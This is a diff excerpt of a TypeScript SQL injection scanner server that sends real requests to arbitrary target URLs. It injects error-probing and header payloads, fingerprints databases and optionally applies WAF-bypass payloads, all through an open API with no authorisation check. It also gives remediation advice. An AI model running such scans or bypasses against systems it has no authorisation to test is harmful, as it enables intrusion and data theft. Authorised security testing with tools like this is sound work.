+  1288→  1288→      const firstParam = params[0];
+  1289→  1289→      const currentValue = url.searchParams.get(firstParam) || '';
+  1290→  1290→      
+  1291→  1291→      // Create a test URL that will likely trigger an error
+  1292→  1292→      const testUrl = new URL(url.toString());
+  1293→  1293→      testUrl.searchParams.set(firstParam, currentValue + "'");
+  1294→  1294→      
+  1295→  1295→      const response = await this.sendRealRequest(testUrl.toString(), 'GET');
+  1296→  1296→      const errorAnalysis = this.checkForSQLErrors(response.body || '');
+  1297→  1297→      
+  1298→  1298→      if (errorAnalysis.hasError && errorAnalysis.database) {
+  1299→  1299→        return errorAnalysis.database;
+  1300→  1300→      }
+  1301→  1301→      
+  1302→  1302→      return undefined;
+  1303→  1303→    } catch (error) {
+  1304→  1304→      return undefined;
+  1305→  1305→    }
+  1306→  1306→  }
+  1307→  1307→
+  1308→  1308→  /**
+  1309→  1309→   * Extract form inputs from HTML page
+  1310→  1310→   */
+  1311→  1311→  private async extractFormInputs(url: string): Promise<Array<{ name: string; value: string }>> {
+  1312→  1312→    try {
+  1313→  1313→      const response = await this.sendRealRequest(url, 'GET');
+  1314→  1314→      const html = response.body || '';
+  1315→  1315→      
+  1316→  1316→      const inputs: Array<{ name: string; value: string }> = [];
+  1317→  1317→      
+  1318→  1318→      // Simple regex-based form input extraction
+  1319→  1319→      const inputRegex = /<input[^>]+name=["']([^"']+)["'][^>]*>/gi;
+  1320→  1320→      let match;
+  1321→  1321→      
+  1322→  1322→      while ((match = inputRegex.exec(html)) !== null) {
+  1323→  1323→        inputs.push({ name: match[1], value: '' });
+  1324→  1324→      }
+  1325→  1325→      
+  1326→  1326→      // Also look for textarea
+  1327→  1327→      const textareaRegex = /<textarea[^>]+name=["']([^"']+)["'][^>]*>/gi;
+  1328→  1328→      while ((match = textareaRegex.exec(html)) !== null) {
+  1329→  1329→        inputs.push({ name: match[1], value: '' });
+  1330→  1330→      }
+  1331→  1331→      
+  1332→  1332→      return inputs.slice(0, 10); // Limit to prevent excessive testing
+  1333→  1333→    } catch (error) {
+  1334→  1334→      return [];
+  1335→  1335→    }
+  1336→  1336→  }
+  1337→  1337→
+  1338→  1338→  /**
+  1339→  1339→   * Test SQL injection via HTTP headers with REAL requests
+  1340→  1340→   */
+  1341→  1341→  private async testHeadersReal(
+  1342→  1342→    url: URL,
+  1343→  1343→    testValue: string,
+  1344→  1344→    request: ScanRequest
+  1345→  1345→  ): Promise<RealVulnerability[]> {
+  1346→  1346→    const vulns: RealVulnerability[] = [];
+  1347→  1347→    const headerPayloads = COMPLETE_PAYLOADS.filter(p => p.category === 'header-based').slice(0, 5);
+  1348→  1348→    
+  1349→  1349→    const headersToTest = [
+  1350→  1350→      { name: 'User-Agent', value: testValue },
+  1351→  1351→      { name: 'Referer', value: url.toString() },
+  1352→  1352→      { name: 'Cookie', value: `session=${testValue}` },
+  1353→  1353→      { name: 'X-Forwarded-For', value: '127.0.0.1' },
+  1354→  1354→    ];
+  1355→  1355→    
+  1356→  1356→    // Get baseline response
+  1357→  1357→    const baseline = await this.sendRealRequest(url.toString(), 'GET');
+  1358→  1358→    
+  1359→  1359→    for (const header of headersToTest.slice(0, 2)) {
+  1360→  1360→      for (const payload of headerPayloads) {
+  1361→  1361→        try {
+  1362→  1362→          await this.enforceRateLimit();
+  1363→  1363→          
+  1364→  1364→          const customHeaders: Record<string, string> = {};
+  1365→  1365→          customHeaders[header.name] = header.value + payload.payload;
+  1366→  1366→          
+  1367→  1367→          const response = await this.sendRealRequest(url.toString(), 'GET', customHeaders);
+  1368→  1368→          
+  1369→  1369→          // Check for SQL errors in response
+  1370→  1370→          const errorAnalysis = this.checkForSQLErrors(response.body || '');
+  1371→  1371→          
+  1372→  1372→          if (errorAnalysis.hasError) {
+  1373→  1373→            vulns.push({
+  1374→  1374→              id: `sqli-hdr-${Date.now()}-${Math.random().toString(36).substring(2, 11)}`,
+  1375→  1375→              type: 'header-based',
+  1376→  1376→              parameter: header.name,
+  1377→  1377→              payload: payload.payload,
+  1378→  1378→              url: url.toString(),
+  1379→  1379→              method: 'GET',
+  1380→  1380→              evidence: {
+  1381→  1381→                requestHeaders: customHeaders,
+  1382→  1382→                responseStatus: response.status,
+  1383→  1383→                responseBodySnippet: errorAnalysis.evidenceSnippet,
+  1384→  1384→                errorPattern: errorAnalysis.matchedPattern
+  1385→  1385→              },
+  1386→  1386→              confidence: Math.round(errorAnalysis.confidence * 100),
+  1387→  1387→              severity: 'high',
+  1388→  1388→              database: errorAnalysis.database,
+  1389→  1389→              remediation: 'Implement parameterized queries and validate/sanitize all header inputs.',
+  1390→  1390→              timestamp: new Date().toISOString()
+  1391→  1391→            });
+  1392→  1392→          }
+  1393→  1393→        } catch (error) {
+  1394→  1394→          continue;
+  1395→  1395→        }
+  1396→  1396→      }
+  1397→  1397→    }
+  1398→  1398→    
+  1399→  1399→    return vulns;
+  1400→  1400→  }
+  1401→  1401→
+  1402→  1402→  /**
+  1403→  1403→   * Enforce rate limiting between requests
+  1404→  1404→   */
+  1405→  1405→  private async enforceRateLimit(): Promise<void> {
+  1406→  1406→    const now = Date.now();
+  1407→  1407→    const timeSinceLastRequest = now - this.lastRequestTime;
+  1408→  1408→    
+  1409→  1409→    if (timeSinceLastRequest < this.rateLimitDelay) {
+  1410→  1410→      const waitTime = this.rateLimitDelay - timeSinceLastRequest;
+  1411→  1411→      await new Promise(resolve => setTimeout(resolve, waitTime));
+  1412→  1412→    }
+  1413→  1413→    
+  1414→  1414→    this.lastRequestTime = Date.now();
+  1415→  1415→  }
+  1416→  1416→
+  1417→  1417→  /**
+  1418→  1418→   * Update scan progress
+  1419→  1419→   */
+  1420→  1420→  private updateProgress(
+  1421→  1421→    scanId: string,
+  1422→  1422→    stage: ScanProgress['stage'],
+  1423→  1423→    currentParameter: string,
+  1424→  1424→    parametersTested: number,
+  1425→  1425→    totalParameters: number,
+  1426→  1426→    payloadsTested: number
+  1427→  1427→  ): void {
+  1428→  1428→    const progress = this.activeScans.get(scanId);
+  1429→  1429→    if (progress) {
+  1430→  1430→      progress.stage = stage;
+  1431→  1431→      progress.currentParameter = currentParameter;
+  1432→  1432→      progress.parametersTested = parametersTested;
+  1433→  1433→      progress.totalParameters = totalParameters;
+  1434→  1434→      progress.payloadsTested = payloadsTested;
+  1435→  1435→      progress.totalPayloads = totalParameters * 30; // Estimate
+  1436→  1436→      progress.percentage = totalParameters > 0 ? Math.round((parametersTested / totalParameters) * 100) : 0;
+  1437→  1437→    }
+  1438→  1438→  }
+  1439→  1439→
+  1440→  1440→  /**
+  1441→  1441→   * Extract parameters from URL and custom parameters
+  1442→  1442→   */
+  1443→  1443→  private extractParameters(
+  1444→  1444→    url: URL,
+  1445→  1445→    customParams?: Record<string, string>
+  1446→  1446→  ): Array<{ name: string; value: string }> {
+  1447→  1447→    const params: Array<{ name: string; value: string }> = [];
+  1448→  1448→    
+  1449→  1449→    // Get URL query parameters
+  1450→  1450→    url.searchParams.forEach((value, name) => {
+  1451→  1451→      params.push({ name, value });
+  1452→  1452→    });
+  1453→  1453→    
+  1454→  1454→    // Add custom parameters
+  1455→  1455→    if (customParams) {
+  1456→  1456→      Object.entries(customParams).forEach(([name, value]) => {
+  1457→  1457→        params.push({ name, value });
+  1458→  1458→      });
+  1459→  1459→    }
+  1460→  1460→    
+  1461→  1461→    return params;
+  1462→  1462→  }
+  1463→  1463→
+  1464→  1464→  /**
+  1465→  1465→   * Select relevant payloads based on parameter context and scan types
+  1466→  1466→   */
+  1467→  1467→  private selectRelevantPayloads(
+  1468→  1468→    paramName: string,
+  1469→  1469→    scanTypes?: string[],
+  1470→  1470→    maxPayloads: number = 30,
+  1471→  1471→    includeWafBypass: boolean = false
+  1472→  1472→  ): Payload[] {
+  1473→  1473→    let payloads = COMPLETE_PAYLOADS;
+  1474→  1474→    
+  1475→  1475→    // Filter by scan types if specified
+  1476→  1476→    if (scanTypes && scanTypes.length > 0) {
+  1477→  1477→      payloads = payloads.filter(p => 
+  1478→  1478→        scanTypes.includes(p.category) || 
+  1479→  1479→        scanTypes.some(t => p.category.includes(t))
+  1480→  1480→      );
+  1481→  1481→    }
+  1482→  1482→    
+  1483→  1483→    // Prioritize basic tests first (error-based before time-based)
+  1484→  1484→    const priorityOrder = ['error-based', 'union-based', 'boolean-based', 'time-based', 'waf-bypass'];
+  1485→  1485→    payloads.sort((a, b) => {
+  1486→  1486→      const aIdx = priorityOrder.indexOf(a.category);
+  1487→  1487→      const bIdx = priorityOrder.indexOf(b.category);
+  1488→  1488→      const aPriority = aIdx === -1 ? 99 : aIdx;
+  1489→  1489→      const bPriority = bIdx === -1 ? 99 : bIdx;
+  1490→  1490→      
+  1491→  1491→      // If same category, prefer non-WAF bypass first unless enabled
+  1492→  1492→      if (aPriority === bPriority) {
+  1493→  1493→        if (includeWafBypass) return 0;
+  1494→  1494→        return a.wafBypass ? 1 : -1;
+  1495→  1495→      }
+  1496→  1496→      
+  1497→  1497→      return aPriority - bPriority;
+  1498→  1498→    });
+  1499→  1499→    
+  1500→  1500→    // If WAF bypass is requested, add those payloads
+  1501→  1501→    if (includeWafBypass) {
+  1502→  1502→      const wafPayloads = COMPLETE_PAYLOADS.filter(p => p.wafBypass);
+  1503→  1503→      payloads = [...payloads, ...wafPayloads];
+  1504→  1504→    }
+  1505→  1505→    
+  1506→  1506→    // Apply limit
+  1507→  1507→    return payloads.slice(0, maxPayloads);
+  1508→  1508→  }
+  1509→  1509→
+  1510→  1510→  /**
+  1511→  1511→   * Get remediation advice for vulnerability type
+  1512→  1512→   */
+  1513→  1513→  private getRemediation(category: string): string {
+  1514→  1514→    const remediations: Record<string, string> = {
+  1515→  1515→      'error-based': 'Use parameterized queries or prepared statements. Never concatenate user input directly into SQL. Implement proper error handling that does not expose database details to users.',
+  1516→  1516→      'union-based': 'Use parameterized queries. Validate and sanitize all inputs against strict allowlists. Implement least privilege database accounts.',
+  1517→  1517→      'boolean-based': 'Use parameterized queries. Ensure consistent error handling that does not reveal information through different response behaviors. Normalize all error responses.',
+  1518→  1518→      'time-based': 'Use parameterized queries. Implement query timeouts at both application and database level. Monitor for anomalous response times as potential attack indicators.',
+  1519→  1519→      'stacked': 'Use parameterized queries. Disable multiple statement execution in database configuration where possible. Use ORM frameworks that prevent stacked queries by design.',
+  1520→  1520→      'header-based': 'Validate and sanitize all header values. Never use header values directly in SQL queries. Use parameterized queries for any header-derived data.',
+  1521→  1521→      'second-order': 'Use parameterized queries everywhere, including when processing stored data. Encode output appropriately. Sanitize stored data before use in any context.',
+  1522→  1522→      'waf-bypass': 'Keep WAF rules updated with latest attack signatures. Use parameterized queries as primary defense, treating WAF as defense-in-depth only.',
+  1523→  1523→      'nosql': 'Use proper NoSQL query builders that support parameterization. Validate input against expected types strictly. Avoid $where, $regex, and similar operators with user input.'
+  1524→  1524→    };
+  1525→  1525→    
+  1526→  1526→    return remediations[category] || 'Implement secure coding practices including parameterized queries, input validation, and output encoding.';
+  1527→  1527→  }
+  1528→  1528→
+  1529→  1529→  /**
+  1530→  1530→   * Get payload statistics
+  1531→  1531→   */
+  1532→  1532→  getPayloadStats(): { total: number; byCategory: Record<string, number>; byDatabase: Record<string, number> } {
+  1533→  1533→    const byCategory: Record<string, number> = {};
+  1534→  1534→    const byDatabase: Record<string, number> = {};
+  1535→  1535→    
+  1536→  1536→    for (const payload of COMPLETE_PAYLOADS) {
+  1537→  1537→      byCategory[payload.category] = (byCategory[payload.category] || 0) + 1;
+  1538→  1538→      for (const db of payload.database) {
+  1539→  1539→        byDatabase[db] = (byDatabase[db] || 0) + 1;
+  1540→  1540→      }
+  1541→  1541→    }
+  1542→  1542→    
+  1543→  1543→    return {
+  1544→  1544→      total: COMPLETE_PAYLOADS.length,
+  1545→  1545→      byCategory,
+  1546→  1546→      byDatabase
+  1547→  1547→    };
+  1548→  1548→  }
+  1549→  1549→
+  1550→  1550→  /**
+  1551→  1551→   * List available scan types
+  1552→  1552→   */
+  1553→  1553→  getScanTypes(): string[] {
+  1554→  1554→    const types = new Set(COMPLETE_PAYLOADS.map(p => p.category));
+  1555→  1555→    return Array.from(types);
+  1556→  1556→  }
+  1557→  1557→
+  1558→  1558→  /**
+  1559→  1559→   * Get recent request logs
+  1560→  1560→   */
+  1561→  1561→  getRequestLogs(limit: number = 50): RequestLog[] {
+  1562→  1562→    return this.requestLog.slice(-limit);
+  1563→  1563→  }
+  1564→  1564→
+  1565→  1565→  /**
+  1566→  1566→   * Get active scan progress
+  1567→  1567→   */
+  1568→  1568→  getScanProgress(scanId?: string): ScanProgress | Map<string, ScanProgress> | undefined {
+  1569→  1569→    if (scanId) {
+  1570→  1570→      return this.activeScans.get(scanId);
+  1571→  1571→    }
+  1572→  1572→    return this.activeScans;
+  1573→  1573→  }
+  1574→  1574→
+  1575→  1575→  /**
+  1576→  1576→   * Calculate summary statistics
+  1577→  1577→   */
+  1578→  1578→  private calculateSummary(vulnerabilities: RealVulnerability[]): ScanResult['summary'] {
+  1579→  1579→    return {
+  1580→  1580→      totalVulns: vulnerabilities.length,
+  1581→  1581→      critical: vulnerabilities.filter(v => v.severity === 'critical').length,
+  1582→  1582→      high: vulnerabilities.filter(v => v.severity === 'high').length,
+  1583→  1583→      medium: vulnerabilities.filter(v => v.severity === 'medium').length,
+  1584→  1584→      low: vulnerabilities.filter(v => v.severity === 'low').length
+  1585→  1585→    };
+  1586→  1586→  }
+  1587→  1587→}
+  1588→  1588→
+  1589→  1589→// ============================================================================
+  1590→  1590→// HTTP API Server
+  1591→  1591→// ============================================================================
+  1592→  1592→
+  1593→  1593→const scanner = new SQLInjectionScanner();
+  1594→  1594→
+  1595→  1595→console.log('[SQL Injection Scanner PRODUCTION] Starting server on port 3040...');
+  1596→  1596→console.log(`[SQL Injection Scanner PRODUCTION] Total payloads loaded: ${scanner.getPayloadStats().total}`);
+  1597→  1597→console.log(`[SQL Injection Scanner PRODUCTION] Scan types available: ${scanner.getScanTypes().join(', ')}`);
+  1598→  1598→
+  1599→  1599→serve({
+  1600→  1600→  port: 3040,
+  1601→  1601→  fetch(req: Request): Response {
+  1602→  1602→    const url = new URL(req.url);
+  1603→  1603→    
+  1604→  1604→    // CORS headers
+  1605→  1605→    const corsHeaders = {
+  1606→  1606→      'Access-Control-Allow-Origin': '*',
+  1607→  1607→      'Access-Control-Allow-Methods': 'GET, POST, OPTIONS',
+  1608→  1608→      'Access-Control-Allow-Headers': 'Content-Type, Authorization',
+  1609→  1609→      'Content-Type': 'application/json'
+  1610→  1610→    };
+  1611→  1611→
+  1612→  1612→    // Handle preflight
+  1613→  1613→    if (req.method === 'OPTIONS') {
+  1614→  1614→      return new Response(null, { status: 204, headers: corsHeaders });
+  1615→  1615→    }
+  1616→  1616→
+  1617→  1617→    // Health check endpoint
+  1618→  1618→    if (url.pathname === '/health') {
+  1619→  1619→      return Response.json({
+  1620→  1620→        status: 'ok',
+  1621→  1621→        service: 'sqli-scanner-prod',
+  1622→  1622→        version: '2.0.0-production',
+  1623→  1623→        mode: 'REAL_HTTP_REQUESTS',
+  1624→  1624→        payloadCount: scanner.getPayloadStats().total,
+  1625→  1625→        features: [
+  1626→  1626→          'Real HTTP Requests (Bun fetch)',
+  1627→  1627→          'Error-Based Detection',
+  1628→  1628→          'Time-Based Blind Detection (with timing)',
+  1629→  1629→          'Boolean-Based Blind Detection',
+  1630→  1630→          'UNION-Based Detection',
+  1631→  1631→          'WAF Detection & Bypass',
+  1632→  1632→          'Database Fingerprinting',
+  1633→  1633→          'Rate Limiting',
+  1634→  1634→          'Progress Tracking'
+  1635→  1635→        ],
+  1636→  1636→        timestamp: new Date().toISOString()
+  1637→  1637→      }, { headers: corsHeaders });
+  1638→  1638→    }
+  1639→  1639→
+  1640→  1640→    // Stats endpoint
+  1641→  1641→    if (url.pathname === '/api/stats') {
+  1642→  1642→      return Response.json({
+  1643→  1643→        success: true,
+  1644→  1644→        data: scanner.getPayloadStats()
+  1645→  1645→      }, { headers: corsHeaders });
+  1646→  1646→    }
+  1647→  1647→
+  1648→  1648→    // Scan types endpoint
+  1649→  1649→    if (url.pathname === '/api/types') {
+  1650→  1650→      return Response.json({
+  1651→  1651→        success: true,
+  1652→  1652→        data: scanner.getScanTypes()
+  1653→  1653→      }, { headers: corsHeaders });
+  1654→  1654→    }
+  1655→  1655→
+  1656→  1656→    // Main scan endpoint - REAL SCANNING
+  1657→  1657→    if (url.pathname === '/api/scan' && req.method === 'POST') {
+  1658→  1658→      return req.json().then(async (body: ScanRequest) => {
+  1659→  1659→        if (!body.target) {
+  1660→  1660→          return Response.json({
+  1661→  1661→            success: false,
+  1662→  1662→            error: 'Target URL is required. Example: { "target": "http://example.com/page?id=1" }'
+  1663→  1663→          }, { status: 400, headers: corsHeaders });
+  1664→  1664→        }
+  1665→  1665→
+  1666→  1666→        // Validate URL format
+  1667→  1667→        try {
+  1668→  1668→          new URL(body.target);
+  1669→  1669→        } catch {
+  1670→  1670→          return Response.json({
+  1671→  1671→            success: false,
+  1672→  1672→            error: 'Invalid URL format. Please provide a valid URL including protocol (http:// or https://)'
+  1673→  1673→          }, { status: 400, headers: corsHeaders });
+  1674→  1674→        }
+  1675→  1675→
+  1676→  1676→        console.log(`[API] Starting REAL scan: ${body.target}`);
+  1677→  1677→        console.log(`[API] Method: ${body.method || 'GET'}, Timeout: ${body.timeout || 10000}ms`);
+  1678→  1678→        
+  1679→  1679→        const result = await scanner.scan(body);
+  1680→  1680→        
+  1681→  1681→        console.log(`[API] Scan complete: ${result.vulnerabilities.length} vulnerabilities found`);
+  1682→  1682→        console.log(`[API] Target reachable: ${result.targetReachable}`);
+  1683→  1683→        if (result.wafDetected) {
+  1684→  1684→          console.log(`[API] WAF was detected during scanning`);
+  1685→  1685→        }
+  1686→  1686→        
+  1687→  1687→        return Response.json(result, { headers: corsHeaders });
+  1688→  1688→      }).catch(error => {
+  1689→  1689→        return Response.json({
+  1690→  1690→          success: false,
+  1691→  1691→          error: 'Invalid JSON body. Expected format: { "target": "http://example.com/page?id=1" }'
+  1692→  1692→        }, { status: 400, headers: corsHeaders });
+  1693→  1693→      });
+  1694→  1694→    }
+  1695→  1695→
+  1696→  1696→    // Quick scan endpoint (limited payloads for speed)
+  1697→  1697→    if (url.pathname === '/api/quick-scan' && req.method === 'POST') {
+  1698→  1698→      return req.json().then(async (body: ScanRequest) => {
+  1699→  1699→        if (!body.target) {
+  1700→  1700→          return Response.json({
+  1701→  1701→            success: false,
+  1702→  1702→            error: 'Target URL is required'
+  1703→  1703→          }, { status: 400, headers: corsHeaders });
+  1704→  1704→        }
+  1705→  1705→
+  1706→  1706→        // Quick scan uses fewer, high-value payloads
+  1707→  1707→        body.scanTypes = ['error-based', 'union-based'];
+  1708→  1708→        body.maxPayloadsPerParam = 15;
+  1709→  1709→        
+  1710→  1710→        const result = await scanner.scan(body);
+  1711→  1711→        
+  1712→  1712→        return Response.json(result, { headers: corsHeaders });
+  1713→  1713→      }).catch(() => {
+  1714→  1714→        return Response.json({
+  1715→  1715→          success: false,
+  1716→  1716→          error: 'Invalid JSON body'
+  1717→  1717→        }, { status: 400, headers: corsHeaders });
+  1718→  1718→      });
+  1719→  1719→    }
+  1720→  1720→
+  1721→  1721→    // Progress endpoint
+  1722→  1722→    if (url.pathname === '/api/progress' && req.method === 'GET') {
+  1723→  1723→      const scanId = url.searchParams.get('scanId');
+  1724→  1724→      const progress = scanner.getScanProgress(scanId || undefined);
+  1725→  1725→      
+  1726→  1726→      return Response.json({
+  1727→  1727→        success: true,
+  1728→  1728→        data: progress
+  1729→  1729→      }, { headers: corsHeaders });
+  1730→  1730→    }
+  1731→  1731→
+  1732→  1732→    // Request logs endpoint
+  1733→  1733→    if (url.pathname === '/api/logs' && req.method === 'GET') {
+  1734→  1734→      const limit = parseInt(url.searchParams.get('limit') || '50');
+  1735→  1735→      return Response.json({
+  1736→  1736→        success: true,
+  1737→  1737→        data: scanner.getRequestLogs(limit)
+  1738→  1738→      }, { headers: corsHeaders });
+  1739→  1739→    }
+  1740→  1740→
+  1741→  1741→    // Payload list endpoint (paginated)
+  1742→  1742→    if (url.pathname === '/api/payloads') {
+  1743→  1743→      const page = parseInt(url.searchParams.get('page') || '1');
+  1744→  1744→      const limit = parseInt(url.searchParams.get('limit') || '50');
+  1745→  1745→      const category = url.searchParams.get('category');
+  1746→  1746→      
+  1747→  1747→      let payloads = COMPLETE_PAYLOADS;
+  1748→  1748→      
+  1749→  1749→      if (category) {
+  1750→  1750→        payloads = payloads.filter(p => p.category === category);
+  1751→  1751→      }
+  1752→  1752→      
+  1753→  1753→      const start = (page - 1) * limit;
+  1754→  1754→      const paginatedPayloads = payloads.slice(start, start + limit);
+  1755→  1755→      
+  1756→  1756→      return Response.json({
+  1757→  1757→        success: true,
+  1758→  1758→        data: {
+  1759→  1759→          payloads: paginatedPayloads,
+  1760→  1760→          pagination: {
+  1761→  1761→            page,
+  1762→  1762→            limit,
+  1763→  1763→            total: payloads.length,
+  1764→  1764→            pages: Math.ceil(payloads.length / limit)
+  1765→  1765→          }
+  1766→  1766→        }
+  1767→  1767→      }, { headers: corsHeaders });
+  1768→  1768→    }
+  1769→  1769→
+  1770→  1770→    // Default 404
+  1771→  1771→    return Response.json({
+  1772→  1772→      success: false,
+  1773→  1773→      error: 'Endpoint not found',
+  1774→  1774→      availableEndpoints: [
+  1775→  1775→        '/health - Service health check',
+  1776→  1776→        '/api/stats - Payload statistics',
+  1777→  1777→        '/api/types - Available scan types',
+  1778→  1778→        '/api/scan - Start real SQL injection scan (POST)',
+  1779→  1779→        '/api/quick-scan - Quick scan with limited payloads (POST)',
+  1780→  1780→        '/api/progress?scanId=X - Get scan progress',
+  1781→  1781→        '/api/logs?limit=N - Get request logs',
+  1782→  1782→        '/api/payloads?page=1&limit=50 - List payloads'
+  1783→  1783→      ]
+  1784→  1784→    }, { status: 404, headers: corsHeaders });
+  1785→  1785→  }
+  1786→  1786→});
+  1787→  1787→
+  1788→  1788→console.log('[SQL Injection Scanner PRODUCTION] Server ready at http://localhost:3040');
+  1789→  1789→console.log('[SQL Injection Scanner PRODUCTION] Making REAL HTTP requests to targets - no simulated results!');
+  1790→  1790→console.log('');
+  1791→  1791→console.log('=== USAGE EXAMPLE ===');
+  1792→  1792→console.log('POST /api/scan');
+  1793→  1793→console.log('{ "target": "http://example.com/page?id=1" }');
+  1794→  1794→console.log('');
+  1795→  1795→console.log('Options:');
+  1796→  1796→console.log('- method: "GET" | "POST" | "PUT"');
+  1797→  1797→console.log('- timeout: request timeout in ms (default: 10000)');
+  1798→  1798→console.log('- scanTypes: ["error-based", "union-based", "boolean-based", "time-based"]');
+  1799→  1799→console.log('- enableWafBypass: true | false (auto-enables if WAF detected)');
+  1800→  1800→console.log('- maxPayloadsPerParam: number of payloads per parameter (default: 30)');
+  1801→  1801→
